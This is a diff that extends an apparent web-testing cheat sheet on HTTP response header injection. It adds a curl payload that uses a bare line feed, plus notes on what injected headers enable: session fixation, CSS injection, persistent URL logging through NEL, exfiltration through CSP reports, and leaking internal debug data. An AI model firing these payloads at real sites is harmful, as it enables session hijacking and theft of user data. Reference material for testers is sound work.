@@ -107,6 +107,21 @@ graphql { installations(
 curl -v "https://target.com/path" \
   -H $'X-Custom: value\r\nInjected-Header: evil'
 
+# Filters that only strip CRLF: try a bare LF (%0a) — Firefox splits header lines on LF alone (HTTP/1.1 only)
+curl -v "https://target.com/redirect?url=x%0aLink:%20<data:text/css,body{display:none}>;rel=stylesheet"
+
+# What a single injected header can buy (see https://portswigger.net/research/response-header-injection):
+#   Clear-Site-Data  -> wipes cookies/storage so Set-Cookie session fixation actually sticks
+#   Link rel=stylesheet -> CSS injection (Firefox)
+#   NEL + Report-To (success_fraction 1.0, huge max_age) -> persistent logger of every URL the victim loads on the origin
+#   CSP/Trusted-Types report-only + report-to -> exfiltrate inline-script samples / DOM sink strings without XSS
+#   Content-Encoding (br/deflate) on a reflected body -> escaped input can still decompress into markup; multiple Content-Type headers: Chrome uses the last parseable one
+
+# Trusted internal / debug headers reachable from outside (https://portswigger.net/research/pwned-as-intended)
+#   Envoy behind another proxy: send X-Envoy-* (retry/timeout/trace/alt-stat-name) from the internet; compare responses
+#   CDN debug: unusual Pragma directives or debug-token headers may dump variables, origin hostnames, API keys
+#   Fuzz ~thousands of header names (Param Miner) against live hosts and diff responses
+
 # URL-encoded variant
 curl -v "https://target.com/redirect?url=https://evil.com%0d%0aSet-Cookie:%20session=attacker"
 
